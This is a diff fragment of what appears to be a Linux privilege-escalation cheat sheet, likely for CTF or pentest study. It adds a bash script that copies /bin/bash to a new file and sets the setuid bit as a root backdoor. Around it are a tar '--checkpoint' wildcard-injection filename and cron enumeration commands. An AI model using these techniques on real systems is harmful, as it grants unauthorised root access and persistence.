@@ -88,6 +88,13 @@ touch /var/www/html/--checkpoint=1
 `cat /etc/crontab` `crontabs` `crontab -l` `crontab -e` 
 or `ps -aux` `ps aux` for running process
 
+```bash
+#!/bin/bash
+
+cp /bin/bash /bin/alvin2
+chmod u+s /bin/alvin2
+```
+
 ### Watch out things like VNC 
 ```
 ps aux
